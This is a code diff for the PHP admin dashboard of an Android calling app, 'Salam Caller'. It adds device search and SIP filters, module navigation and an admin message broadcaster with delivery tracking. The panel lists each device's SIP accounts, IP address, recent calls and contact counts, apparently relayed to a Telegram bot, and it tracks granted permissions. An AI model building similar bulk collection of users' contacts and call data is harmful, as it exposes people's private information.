+                                <span class="pill <?= $isOnNow ? 'pill-green' : 'pill-gray' ?>" style="padding:2px 8px; font-size:10.5px;"><?= $isOnNow ? 'Online' : 'Offline' ?></span>
+                            </div>
+
+                            <div style="display:flex; gap:8px; margin-top:auto;">
+                                <button type="button" class="btn btn-sm" style="flex:1;" onclick="openDeviceInspector(<?= h((string)json_encode($did)) ?>)">
+                                    <?= icon_svg('eye', 14) ?> Inspect Telemetry
+                                </button>
+                                <button type="button" class="btn btn-soft btn-sm" onclick="openLiveChatWithDevice(<?= h((string)json_encode($did)) ?>)">
+                                    <?= icon_svg('message', 14) ?> Chat
+                                </button>
+                            </div>
+                        </div>
+                    <?php endforeach; ?>
+                </div>
+            <?php endif; ?>
+        </section>
+
+        <!-- Devices Monitor Grid View -->
+        <section id="devices" class="module-sec hidden" data-sec="devices" data-title="Live Devices Monitor Grid">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--emerald);"><?= icon_svg('devices', 16) ?></span>
@@ -1841,11 +2981,14 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                     <span class="pill pill-green"><?= $onlineDevices ?> Online</span>
                 </h2>
                 <div style="display:flex; flex-wrap:wrap; gap:8px; align-items:center;">
+                    <input type="text" id="devicesSearchInput" placeholder="Search model, ID, SIP, IP..." oninput="filterDevices()" style="width:210px; margin-bottom:0; padding:7px 12px; font-size:12.5px;">
                     <div class="seg-group">
-                        <button type="button" class="seg-btn active" onclick="filterDevices('all', this)">All</button>
-                        <button type="button" class="seg-btn" onclick="filterDevices('online', this)">Online</button>
-                        <button type="button" class="seg-btn" onclick="filterDevices('incall', this)">In Call</button>
-                        <button type="button" class="seg-btn" onclick="filterDevices('offline', this)">Offline</button>
+                        <button type="button" class="seg-btn active" onclick="filterDevices('all', this)">All (<span id="devFilterAllCnt"><?= $totalDevices ?></span>)</button>
+                        <button type="button" class="seg-btn" onclick="filterDevices('online', this)">Online (<span id="devFilterOnlineCnt"><?= $onlineDevices ?></span>)</button>
+                        <button type="button" class="seg-btn" onclick="filterDevices('offline', this)">Offline (<span id="devFilterOfflineCnt"><?= $offlineDevices ?></span>)</button>
+                        <button type="button" class="seg-btn" onclick="filterDevices('sip_yes', this)">SIP Logged In (<span id="devFilterSipYesCnt"><?= $sipLoggedInDevicesCount ?></span>)</button>
+                        <button type="button" class="seg-btn" onclick="filterDevices('sip_no', this)">No SIP Login (<span id="devFilterSipNoCnt"><?= $noSipDevicesCount ?></span>)</button>
+                        <button type="button" class="seg-btn" onclick="filterDevices('incall', this)">In Call (<span id="devFilterInCallCnt"><?= $liveActiveCalls ?></span>)</button>
                     </div>
                     <div class="seg-group">
                         <button type="button" id="devViewGridBtn" class="seg-btn active" onclick="setSectionView('devices', 'grid')"><?= icon_svg('grid', 13) ?> Grid</button>
@@ -1865,14 +3008,16 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                         $online = ((int)$d['is_online'] === 1) && ((int)$d['last_seen_at'] >= $cutoff);
                         $inCall = $online && ((int)$d['active_call'] === 1);
                         $isBlocked = ((int)($d['is_blocked'] ?? 0) === 1);
-                        $statusKey = $inCall ? 'online incall' : ($online ? 'online' : 'offline');
+                        $hasSip = trim((string)($d['sip_username'] ?? '')) !== '' || !empty($devicesInspectorData[$devId]['sip_accounts']);
+                        $statusKey = ($inCall ? 'online incall' : ($online ? 'online' : 'offline')) . ($hasSip ? ' sip_yes' : ' sip_no');
                         $contactTotal = (int)($d['contacts_count'] ?? 0);
                         $lastCallLabel = trim((string)($d['last_call_number'] ?? ''));
                         $lastDir = trim((string)($d['last_call_direction'] ?? ''));
                         $lastDur = trim((string)($d['last_call_duration'] ?? ''));
                         $lastTime = trim((string)($d['last_call_time'] ?? ''));
+                        $devSearchHay = strtolower('#' . $d['device_serial'] . ' ' . $d['device_model'] . ' ' . $devId . ' ' . $d['sip_username'] . ' ' . ($d['sip_display_name'] ?? '') . ' ' . $d['sip_server'] . ' ' . ($d['ip_address'] ?? '') . ' ' . ($d['network_info'] ?? ''));
                     ?>
-                        <div class="card device-card" data-device-status="<?= $statusKey ?>" style="display:flex; flex-direction:column; gap:12px;">
+                        <div class="card device-card" data-device-status="<?= $statusKey ?>" data-search="<?= h($devSearchHay) ?>" style="display:flex; flex-direction:column; gap:12px;">
                             <div class="card-head" style="margin-bottom:0;">
                                 <div class="card-title-wrap">
                                     <span class="icon-badge" style="--c: <?= $inCall ? 'var(--crimson)' : ($online ? 'var(--emerald)' : '#64748b') ?>;">
@@ -1880,7 +3025,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                                     </span>
                                     <div>
                                         <h2>#<?= (int)$d['device_serial'] ?> • <?= h((string)$d['device_model'] ?: 'Android Device') ?></h2>
-                                        <small>Apps Version: v<?= h((string)$d['app_version'] ?: '1.0') ?> • Android <?= h((string)$d['android_version'] ?: '?') ?></small>
+                                        <small>Apps Version: v<?= h((string)$d['app_version'] ?: '4.0') ?> • Android <?= h((string)$d['android_version'] ?: '?') ?></small>
                                     </div>
                                 </div>
                                 <div style="display:flex; gap:5px; flex-wrap:wrap; justify-content:flex-end;">
@@ -2065,8 +3210,11 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                                     $online = ((int)$d['is_online'] === 1) && ((int)$d['last_seen_at'] >= $cutoff);
                                     $inCall = $online && ((int)$d['active_call'] === 1);
                                     $contactTotal = (int)($d['contacts_count'] ?? 0);
+                                    $tblHasSip = trim((string)($d['sip_username'] ?? '')) !== '' || !empty($devicesInspectorData[$devId]['sip_accounts']);
+                                    $tblStatusKey = ($inCall ? 'online incall' : ($online ? 'online' : 'offline')) . ($tblHasSip ? ' sip_yes' : ' sip_no');
+                                    $tblSearchHay = strtolower('#' . $d['device_serial'] . ' ' . $d['device_model'] . ' ' . $devId . ' ' . $d['sip_username'] . ' ' . ($d['sip_display_name'] ?? '') . ' ' . $d['sip_server'] . ' ' . ($d['ip_address'] ?? '') . ' ' . ($d['network_info'] ?? ''));
                                 ?>
-                                    <tr>
+                                    <tr data-device-status="<?= $tblStatusKey ?>" data-search="<?= h($tblSearchHay) ?>">
                                         <td><strong>#<?= (int)$d['device_serial'] ?></strong></td>
                                         <td><?= h((string)($d['device_model'] ?: 'Android')) ?></td>
                                         <td class="mono" style="cursor:pointer;" onclick="copyValueWithToast(<?= h((string)json_encode($devId)) ?>, 'Device ID', this)" title="Click to copy Device ID"><?= h($devId) ?></td>
@@ -2076,7 +3224,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                                         <td><?= $inCall ? 'LIVE' : (int)($d['total_connected_calls'] ?? 0) ?> / <?= (int)($d['total_failed_calls'] ?? 0) ?></td>
                                         <td style="cursor:pointer;" onclick="copyValueWithToast(<?= h((string)json_encode((string)($d['network_info'] ?: '—'))) ?>, 'Network Info', this)" title="Click to copy Network Info"><?= h((string)($d['network_info'] ?: '—')) ?></td>
                                         <td><span class="pill <?= $online ? 'pill-green' : 'pill-gray' ?>"><?= $online ? 'Online' : 'Offline' ?></span></td>
-                                        <td>v<?= h((string)($d['app_version'] ?: '3.0')) ?></td>
+                                        <td>v<?= h((string)($d['app_version'] ?: '4.0')) ?></td>
                                         <td><?= $contactTotal ?> → Bot</td>
                                         <td>
                                             <button type="button" class="btn btn-primary btn-sm" onclick="openDeviceInspector(<?= h((string)json_encode($devId)) ?>)"><?= icon_svg('eye', 13) ?> View</button>
@@ -2097,16 +3245,16 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
             <?php endif; ?>
         </section>
 
-        <!-- Maintenance, Update & Push Notification Grid (With Live Countdown Timers) -->
-        <section id="controls" class="module-sec" data-sec="controls">
+        <!-- Maintenance & App Update Controls -->
+        <section id="controls" class="module-sec hidden" data-sec="controls" data-title="Maintenance &amp; App Update">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--amber);"><?= icon_svg('wrench', 16) ?></span>
-                    <span>Maintenance, App Update &amp; Push Notifications</span>
+                    <span>Maintenance &amp; App Update Control</span>
                 </h2>
             </div>
 
-            <div class="grid-3">
+            <div class="grid-2">
                 <!-- Maintenance Control Card -->
                 <div class="card">
                     <div class="card-head">
@@ -2217,11 +3365,11 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                             </div>
                             <div>
                                 <label>Version Name</label>
-                                <input type="text" name="update_version_name" value="<?= h($updName) ?>" placeholder="e.g. 3.0">
+                                <input type="text" name="update_version_name" value="<?= h($updName) ?>" placeholder="e.g. 4.0">
                             </div>
                         </div>
                         <label>APK Download Link (https://...)</label>
-                        <input type="url" name="update_download_url" value="<?= h($updUrl) ?>" placeholder="https://salam864.shop/Salam_Caller/SalamCaller_v3.apk">
+                        <input type="url" name="update_download_url" value="<?= h($updUrl) ?>" placeholder="https://salam864.shop/Salam_Caller/SalamCaller_v4.apk">
                         <label>Countdown Date &amp; Time (Optional)</label>
                         <input id="updUntilInput" type="datetime-local" name="update_until_dt" value="<?= h($updUntilInput) ?>">
                         <div class="preset-row">
@@ -2236,35 +3384,97 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                         <button class="btn btn-green" type="submit" style="width:100%;"><?= icon_svg('download', 15) ?> Save Update Settings</button>
                     </form>
                 </div>
+            </div>
+        </section>
 
-                <!-- Push Notification Bell Inbox Card -->
+        <!-- Dedicated Module: Admin Message & Notification Bell Broadcast with Live Preview -->
+        <section id="notifications" class="module-sec hidden" data-sec="notifications" data-title="Admin Message &amp; Notification Bell">
+            <div class="sec-bar">
+                <h2 class="sec-title">
+                    <span class="icon-badge icon-badge-sm" style="--c: var(--blue);"><?= icon_svg('bell', 16) ?></span>
+                    <span>Admin Message Broadcast &amp; Notification Bell</span>
+                    <span class="pill pill-blue"><?= count($notifHistoryRows) ?> Messages</span>
+                </h2>
+            </div>
+
+            <div class="grid-2">
+                <!-- Composer Card -->
                 <div class="card">
                     <div class="card-head">
                         <div class="card-title-wrap">
-                            <span class="icon-badge" style="--c: var(--blue);"><?= icon_svg('bell', 20) ?></span>
+                            <span class="icon-badge" style="--c: var(--blue);"><?= icon_svg('megaphone', 20) ?></span>
                             <div>
-                                <h2>Notification Inbox Broadcast</h2>
-                                <small>Delivered silently to top Bell Icon (Zero disruptive popups)</small>
+                                <h2>Compose Admin Message</h2>
+                                <small>Delivered silently to every user's Notification Bell &amp; Inbox</small>
                             </div>
                         </div>
-                        <span class="pill <?= !empty($notifHistoryRows) ? 'pill-blue' : 'pill-gray' ?>"><?= count($notifHistoryRows) ?> in Inbox</span>
+                        <span class="pill pill-green">Instant Sync</span>
                     </div>
+
+                    <div style="font-size:11.5px; font-weight:700; color:var(--muted); margin-bottom:6px;">Quick Message Templates:</div>
+                    <div class="preset-row" style="margin-bottom:12px;">
+                        <button type="button" class="preset-btn" onclick="applyBroadcastPreset('Salam Caller v4.0 Live', 'New faster calling server &amp; balance check is now active! Update or restart app for best call quality.', 'https://salam864.shop/')">v4.0 Launch</button>
+                        <button type="button" class="preset-btn" onclick="applyBroadcastPreset('Scheduled Maintenance', 'We are upgrading our SIP voice servers for crystal-clear HD audio. Calling will stabilize shortly.', '')">Server Upgrade</button>
+                        <button type="button" class="preset-btn" onclick="applyBroadcastPreset('24/7 Support Desk Ready', 'Need balance recharge or SIP account setup? Tap Live Chat inside Settings anytime!', '')">Support Ready</button>
+                        <button type="button" class="preset-btn" onclick="applyBroadcastPreset('Special Bonus Rates', 'Low international VoIP rates are now active on all SIP routes. Check your balance now!', 'https://salam864.shop/')">Promo Rates</button>
+                    </div>
+
                     <form method="post">
                         <input type="hidden" name="csrf_token" value="<?= h($token) ?>">
                         <input type="hidden" name="act" value="send_notification">
-                        <label>Notification Title</label>
-                        <input type="text" name="notif_title" placeholder="e.g. New Feature / Update Ready" required>
-                        <label>Notification Message</label>
-                        <textarea name="notif_message" placeholder="Write message, changelog or announcement for user Notification Bell..." required></textarea>
-                        <label>Optional Action Link (https://...)</label>
-                        <input type="url" name="notif_url" placeholder="https://salam864.shop/...">
-                        <button class="btn" type="submit" style="width:100%;"><?= icon_svg('bell', 15) ?> Send to Notification Bell</button>
+                        <label>Admin Message Title</label>
+                        <input type="text" id="notifTitleInput" name="notif_title" placeholder="e.g. Important Notice / New Update Ready" oninput="updateBroadcastPreview()" required>
+                        <label>Message Body</label>
+                        <textarea id="notifMsgInput" name="notif_message" placeholder="Write message, changelog or announcement for users..." oninput="updateBroadcastPreview()" required style="min-height:92px;"></textarea>
+                        <label>Optional Action Button Link (https://...)</label>
+                        <input type="url" id="notifUrlInput" name="notif_url" placeholder="https://salam864.shop/..." oninput="updateBroadcastPreview()">
+                        <button class="btn" type="submit" style="width:100%;"><?= icon_svg('bell', 15) ?> Publish Admin Message to App Bell</button>
                     </form>
+                </div>
+
+                <!-- Live App Bell Preview + History -->
+                <div class="card">
+                    <div class="card-head">
+                        <div class="card-title-wrap">
+                            <span class="icon-badge" style="--c: var(--indigo);"><?= icon_svg('sparkles', 20) ?></span>
+                            <div>
+                                <h2>Live User App Preview</h2>
+                                <small>How this message looks inside Salam Caller</small>
+                            </div>
+                        </div>
+                        <span class="pill pill-indigo">Live Mockup</span>
+                    </div>
+
+                    <div class="msg-preview-phone">
+                        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:12px; font-size:12px; color:#94a3b8;">
+                            <span style="font-weight:700; color:#e2e8f0;">Salam Caller • Bell Inbox</span>
+                            <span style="display:inline-flex; align-items:center; gap:5px; background:rgba(59,130,246,0.22); color:#93c5fd; padding:3px 9px; border-radius:999px; font-weight:700;">
+                                <?= icon_svg('bell', 12) ?> NEW
+                            </span>
+                        </div>
+                        <div class="msg-preview-card">
+                            <div style="display:flex; align-items:center; gap:9px; margin-bottom:7px;">
+                                <span class="icon-badge icon-badge-sm" style="--c: var(--blue);"><?= icon_svg('megaphone', 15) ?></span>
+                                <div style="min-width:0;">
+                                    <div id="previewNotifTitle" style="font-weight:800; font-size:14px; color:#0f172a;">
+                                        <?= $activeNotif ? h((string)$activeNotif['title']) : 'Admin Announcement Title' ?>
+                                    </div>
+                                    <div style="font-size:11px; color:#64748b;">Just now • Official Admin Notice</div>
+                                </div>
+                            </div>
+                            <div id="previewNotifBody" style="font-size:12.5px; color:#334155; line-height:1.45;">
+                                <?= $activeNotif ? h((string)$activeNotif['message']) : 'Type your message on the left to preview how it renders beautifully on user devices.' ?>
+                            </div>
+                            <div id="previewNotifLinkWrap" class="<?= ($activeNotif && trim((string)($activeNotif['action_url'] ?? '')) !== '') ? '' : 'hidden' ?>" style="margin-top:9px; padding-top:8px; border-top:1px solid #e2e8f0; font-size:11.5px; font-weight:700; color:var(--blue);">
+                                <?= icon_svg('link', 12) ?> <span id="previewNotifUrl"><?= h((string)($activeNotif['action_url'] ?? '')) ?></span>
+                            </div>
+                        </div>
+                    </div>
 
                     <?php if (!empty($notifHistoryRows)): ?>
-                        <div class="notif-hist-box">
+                        <div class="notif-hist-box" style="margin-top:0; border-top:none; padding-top:0;">
                             <div style="display:flex; justify-content:space-between; align-items:center; gap:8px;">
-                                <span style="font-size:11px; font-weight:800; color:var(--blue);">IN-APP BELL HISTORY (<?= count($notifHistoryRows) ?>)</span>
+                                <span style="font-size:11px; font-weight:800; color:var(--blue);">BROADCAST HISTORY (<?= count($notifHistoryRows) ?>)</span>
                                 <form method="post" style="margin:0;" onsubmit="return confirm('Delete all notification history from user inbox?');">
                                     <input type="hidden" name="csrf_token" value="<?= h($token) ?>">
                                     <input type="hidden" name="act" value="clear_all_notifications">
@@ -2272,31 +3482,45 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                                 </form>
                             </div>
                             <?php foreach ($notifHistoryRows as $nRow):
+                                $nId = (int)$nRow['id'];
                                 $nActive = ((int)($nRow['is_active'] ?? 0)) === 1;
                                 $nUrl = trim((string)($nRow['action_url'] ?? ''));
+                                $nDeliv = $notifDeliveryMap[$nId] ?? 0;
+                                $nPend = max(0, $totalDevices - $nDeliv);
+                                $nPct = $totalDevices > 0 ? min(100, (int)round(($nDeliv / $totalDevices) * 100)) : 0;
                             ?>
-                                <div class="notif-hist-item">
+                                <div class="notif-hist-item" data-notif-id="<?= $nId ?>">
                                     <div style="display:flex; justify-content:space-between; align-items:flex-start; gap:6px;">
                                         <div style="min-width:0; flex:1;">
-                                            <div style="font-weight:800; font-size:13px; display:flex; align-items:center; gap:6px;">
+                                            <div style="font-weight:800; font-size:13px; display:flex; align-items:center; gap:6px; flex-wrap:wrap;">
                                                 <span><?= h((string)$nRow['title']) ?></span>
                                                 <?php if ($nActive): ?><span class="pill pill-green" style="font-size:10px; padding:2px 7px;">LATEST</span><?php endif; ?>
+                                                <span id="notifDelivPill_<?= $nId ?>" class="pill <?= $nDeliv >= $totalDevices && $totalDevices > 0 ? 'pill-green' : 'pill-blue' ?>" style="font-size:10px; padding:2px 7px;">
+                                                    Delivered: <?= $nDeliv ?> / <?= $totalDevices ?> (<?= $nPct ?>%) • Pending: <?= $nPend ?>
+                                                </span>
                                             </div>
                                             <div style="font-size:12px; color:#334155; margin-top:2px;"><?= h((string)$nRow['message']) ?></div>
+                                            <div style="margin-top:6px; height:5px; border-radius:999px; background:#e2e8f0; overflow:hidden;">
+                                                <div id="notifDelivBar_<?= $nId ?>" style="height:100%; width:<?= $nPct ?>%; background:<?= $nPct >= 100 ? 'var(--emerald)' : 'var(--blue)' ?>; transition:width 0.3s ease;"></div>
+                                            </div>
                                             <?php if ($nUrl !== ''): ?>
-                                                <div class="mono" style="font-size:11px; color:var(--blue); margin-top:3px; word-break:break-all;"><?= icon_svg('link', 11) ?> <?= h($nUrl) ?></div>
+                                                <div class="mono" style="font-size:11px; color:var(--blue); margin-top:4px; word-break:break-all;"><?= icon_svg('link', 11) ?> <?= h($nUrl) ?></div>
                                             <?php endif; ?>
                                             <div style="font-size:10.5px; color:var(--muted); margin-top:3px;"><?= date('d M Y, h:i A', (int)$nRow['created_at']) ?></div>
                                         </div>
                                         <form method="post" style="margin:0;">
                                             <input type="hidden" name="csrf_token" value="<?= h($token) ?>">
                                             <input type="hidden" name="act" value="delete_notification">
-                                            <input type="hidden" name="notif_id" value="<?= (int)$nRow['id'] ?>">
+                                            <input type="hidden" name="notif_id" value="<?= $nId ?>">
                                             <button class="btn btn-outline btn-sm" type="submit" title="Delete notification" style="padding:5px 8px; color:var(--crimson); border-color:#fecaca;"><?= icon_svg('trash', 13) ?></button>
                                         </form>
                                     </div>
                                 </div>
                             <?php endforeach; ?>
+                        </div>
+                    <?php else: ?>
+                        <div style="text-align:center; padding:18px; color:var(--muted); font-size:12.5px; background:var(--surface-soft); border-radius:14px;">
+                            No admin broadcast messages published yet.
                         </div>
                     <?php endif; ?>
                 </div>
@@ -2304,7 +3528,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         </section>
 
         <!-- Full App Feature Switchboard Grid -->
-        <section id="features" class="module-sec" data-sec="features">
+        <section id="features" class="module-sec hidden" data-sec="features" data-title="Remote App Feature Controls">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--indigo);"><?= icon_svg('sliders', 16) ?></span>
@@ -2515,9 +3739,19 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                     <button class="btn" type="submit"><?= icon_svg('sliders', 15) ?> Apply All Feature, Item &amp; Developer Controls</button>
                 </form>
             </div>
+        </section>
 
-            <!-- Dynamic OTA App Tools & System Items Builder (Add / Edit / Delete without Reinstalling App) -->
-            <div class="grid-2" style="margin-top:16px;">
+        <!-- Dynamic OTA App Tools & System Items Builder (Dedicated Module) -->
+        <section id="dynamic" class="module-sec hidden" data-sec="dynamic" data-title="Dynamic OTA App Items">
+            <div class="sec-bar">
+                <h2 class="sec-title">
+                    <span class="icon-badge icon-badge-sm" style="--c: var(--emerald);"><?= icon_svg('grid', 16) ?></span>
+                    <span>Dynamic OTA App Items Builder</span>
+                    <span class="pill pill-green"><?= count($dynamicItemsList) ?> Items</span>
+                </h2>
+            </div>
+
+            <div class="grid-2">
                 <div class="card" id="dynItemFormCard">
                     <div class="card-head">
                         <div class="card-title-wrap">
@@ -2707,7 +3941,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         </section>
 
         <!-- Messenger-Style Isolated 1-on-1 Live Chat Admin Section -->
-        <section id="livechat" class="module-sec" data-sec="livechat">
+        <section id="livechat" class="module-sec hidden" data-sec="livechat" data-title="Live Support Chat (Private Messenger)">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--emerald);"><?= icon_svg('message', 16) ?></span>
@@ -2829,7 +4063,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         </section>
 
         <!-- Telegram Instant Report Analytics (Zero Heavy Data Saved on cPanel) -->
-        <section id="reports" class="module-sec" data-sec="reports">
+        <section id="reports" class="module-sec hidden" data-sec="reports" data-title="Telegram Instant Report Counters">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--tg);"><?= icon_svg('send', 16) ?></span>
@@ -2914,7 +4148,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         </section>
 
         <!-- Telegram Relay & Security Grid -->
-        <section id="relay" class="module-sec" data-sec="relay">
+        <section id="relay" class="module-sec hidden" data-sec="relay" data-title="Telegram Bot Relay &amp; Security">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--tg);"><?= icon_svg('send', 16) ?></span>
@@ -2980,7 +4214,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         </section>
 
         <!-- Developer & About Card (Exact 3x3 Icon-Badge Tile Grid!) -->
-        <section id="developer" class="module-sec" data-sec="developer">
+        <section id="developer" class="module-sec hidden" data-sec="developer" data-title="Developer &amp; About">
             <div class="sec-bar">
                 <h2 class="sec-title">
                     <span class="icon-badge icon-badge-sm" style="--c: var(--cobalt);"><?= icon_svg('user', 16) ?></span>
@@ -3056,20 +4290,201 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
 <script>
 var CURRENT_ACTIVE_CHAT_DEVICE = <?= json_encode($activeChatDevice, JSON_HEX_TAG | JSON_HEX_AMP | JSON_HEX_APOS | JSON_HEX_QUOT) ?>;
 var LAST_CHAT_RENDER_SIG = '';
+var CSRF_TOKEN = <?= json_encode($token) ?>;
+var LAST_KNOWN_MAX_SERIAL = <?= (int)$maxDeviceSerial ?>;
+var INITIAL_BELL_COUNT = <?= (int)($newDevicesCount + $totalUnreadChat) ?>;
+var CURRENT_DAILY_FILTER = 'all';
+var CURRENT_SIP_FILTER = 'all';
+var CURRENT_PERM_FILTER = 'all';
+var CURRENT_DEV_FILTER = 'all';
 
-function selectModule(mod, btn) {
-    document.querySelectorAll('.hub-tile').forEach(function (t) { t.classList.remove('active'); });
-    if (btn) btn.classList.add('active');
+(function () {
+    var topBellB = document.getElementById('topBellBadge');
+    if (topBellB && INITIAL_BELL_COUNT > 0) {
+        topBellB.textContent = INITIAL_BELL_COUNT;
+        topBellB.classList.remove('hidden');
+    }
+})();
+
+function selectModule(mod) {
+    if (!mod || mod === 'all') mod = 'home';
+    var targetSec = document.querySelector('.module-sec[data-sec="' + mod + '"]');
+    if (!targetSec) mod = 'home';
+
     document.querySelectorAll('.module-sec').forEach(function (sec) {
         var name = sec.getAttribute('data-sec');
-        if (mod === 'all') {
-            sec.classList.remove('hidden');
-        } else {
-            var visible = (name === mod) || (mod === 'devices' && name === 'overview');
-            sec.classList.toggle('hidden', !visible);
-        }
+        sec.classList.toggle('hidden', name !== mod);
     });
-    try { localStorage.setItem('salam_admin_module', mod); } catch (e) {}
+
+    var backBar = document.getElementById('moduleBackBar');
+    var heading = document.getElementById('activeModuleHeading');
+    if (backBar) {
+        backBar.classList.toggle('hidden', mod === 'home');
+    }
+    if (heading && mod !== 'home' && targetSec) {
+        heading.textContent = targetSec.getAttribute('data-title') || mod.toUpperCase();
+    }
+    document.querySelectorAll('.quick-dock-chip').forEach(function (chip) {
+        chip.classList.toggle('active', chip.getAttribute('data-quick-mod') === mod);
+    });
+
+    try { localStorage.setItem('salam_admin_module_v4', mod); } catch (e) {}
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+}
+
+function filterLauncherGrid() {
+    var el = document.getElementById('globalHubSearch');
+    var q = el ? (el.value || '').toLowerCase().trim() : '';
+    document.querySelectorAll('#launcherGrid .launcher-card').forEach(function (card) {
+        var hay = (card.getAttribute('data-search') || '') + ' ' + (card.textContent || '').toLowerCase();
+        card.classList.toggle('hidden', q !== '' && hay.indexOf(q) === -1);
+    });
+}
+
+function setDailyDatePreset(val, btn) {
+    CURRENT_DAILY_FILTER = val || 'all';
+    var picker = document.getElementById('dailyDatePicker');
+    if (picker) {
+        picker.value = (val && val !== 'all' && val !== 'new_only') ? val : '';
+    }
+    var parent = btn && btn.parentElement;
+    if (parent) {
+        parent.querySelectorAll('.seg-btn').forEach(function (b) { b.classList.remove('active'); });
+        btn.classList.add('active');
+    }
+    filterDailyCards();
+}
+function onDailyDatePickerChange() {
+    var picker = document.getElementById('dailyDatePicker');
+    CURRENT_DAILY_FILTER = (picker && picker.value) ? picker.value : 'all';
+    document.querySelectorAll('#daily .seg-group .seg-btn').forEach(function (b) { b.classList.remove('active'); });
+    filterDailyCards();
+}
+function filterDailyCards() {
+    var qEl = document.getElementById('dailySearchInput');
+    var q = qEl ? (qEl.value || '').toLowerCase().trim() : '';
+    document.querySelectorAll('#dailyTimelineContainer .daily-date-group').forEach(function (grp) {
+        var visibleInGroup = 0;
+        grp.querySelectorAll('.daily-item-card').forEach(function (card) {
+            var dt = card.getAttribute('data-date') || '';
+            var isNew = card.getAttribute('data-is-new') === '1';
+            var hay = card.getAttribute('data-search') || '';
+            var okDate = true;
+            if (CURRENT_DAILY_FILTER === 'new_only') {
+                okDate = isNew;
+            } else if (CURRENT_DAILY_FILTER && CURRENT_DAILY_FILTER !== 'all') {
+                okDate = (dt === CURRENT_DAILY_FILTER);
+            }
+            var okSearch = !q || hay.indexOf(q) !== -1;
+            var show = okDate && okSearch;
+            card.classList.toggle('hidden', !show);
+            if (show) visibleInGroup++;
+        });
+        grp.classList.toggle('hidden', visibleInGroup === 0);
+    });
+}
+
+function setSipFilter(mode, btn) {
+    CURRENT_SIP_FILTER = mode || 'all';
+    var parent = btn && btn.parentElement;
+    if (parent) {
+        parent.querySelectorAll('.seg-btn').forEach(function (b) { b.classList.remove('active'); });
+        btn.classList.add('active');
+    }
+    filterSipCards();
+}
+function filterSipCards() {
+    var qEl = document.getElementById('sipCardsSearch');
+    var q = qEl ? (qEl.value || '').toLowerCase().trim() : '';
+    document.querySelectorAll('#sipCardsContainer .sip-login-card').forEach(function (card) {
+        var isAct = card.getAttribute('data-active') === '1';
+        var isOn = card.getAttribute('data-online') === '1';
+        var hay = card.getAttribute('data-search') || '';
+        var okMode = (CURRENT_SIP_FILTER === 'all') || (CURRENT_SIP_FILTER === 'active' && isAct) || (CURRENT_SIP_FILTER === 'online' && isOn);
+        var okSearch = !q || hay.indexOf(q) !== -1;
+        card.classList.toggle('hidden', !(okMode && okSearch));
+    });
+}
+
+function setPermFilter(mode, btn) {
+    CURRENT_PERM_FILTER = mode || 'all';
+    var parent = btn && btn.parentElement;
+    if (parent) {
+        parent.querySelectorAll('.seg-btn').forEach(function (b) { b.classList.remove('active'); });
+        btn.classList.add('active');
+    }
+    filterPermCards();
+}
+function filterPermCards() {
+    var qEl = document.getElementById('permSearchInput');
+    var q = qEl ? (qEl.value || '').toLowerCase().trim() : '';
+    document.querySelectorAll('#permCardsContainer .perm-device-card').forEach(function (card) {
+        var isNew = card.getAttribute('data-is-new') === '1';
+        var granted = parseInt(card.getAttribute('data-granted') || '0', 10);
+        var hay = card.getAttribute('data-search') || '';
+        var okMode = (CURRENT_PERM_FILTER === 'all') || (CURRENT_PERM_FILTER === 'new' && isNew) || (CURRENT_PERM_FILTER === 'full' && granted >= 4);
+        var okSearch = !q || hay.indexOf(q) !== -1;
+        card.classList.toggle('hidden', !(okMode && okSearch));
+    });
+}
+
+function markNewDevicesSeen(btn) {
+    if (btn) btn.disabled = true;
+    var fd = new FormData();
+    fd.append('csrf_token', CSRF_TOKEN);
+    fd.append('act', 'mark_devices_seen');
+    fd.append('ajax', '1');
+    fetch('admin.php', { method: 'POST', body: fd, credentials: 'same-origin' })
+        .then(function (r) { return r.json(); })
+        .then(function (res) {
+            if (res && res.ok) {
+                var dailyBadge = document.getElementById('badgeDailyNew');
+                var topBellBadge = document.getElementById('topBellBadge');
+                var homeAlertBtn = document.getElementById('homeNewDevAlertBtn');
+                var pill = document.getElementById('dailyNewBadgePill');
+                if (dailyBadge) {
+                    dailyBadge.classList.remove('pulse');
+                    dailyBadge.classList.add('badge-blue');
+                    dailyBadge.textContent = document.getElementById('kpiTodayActiveSub') ? document.getElementById('kpiTodayActiveSub').textContent : '0';
+                }
+                if (topBellBadge) topBellBadge.classList.add('hidden');
+                if (homeAlertBtn) homeAlertBtn.classList.add('hidden');
+                if (btn) btn.classList.add('hidden');
+                if (pill) {
+                    pill.className = 'pill pill-blue';
+                    pill.textContent = 'All Caught Up';
+                }
+                showCopyToast('All new devices marked as seen!');
+            }
+        })
+        .catch(function () {
+            if (btn) btn.disabled = false;
+        });
+}
+
+function updateBroadcastPreview() {
+    var tEl = document.getElementById('notifTitleInput');
+    var mEl = document.getElementById('notifMsgInput');
+    var uEl = document.getElementById('notifUrlInput');
+    var pT = document.getElementById('previewNotifTitle');
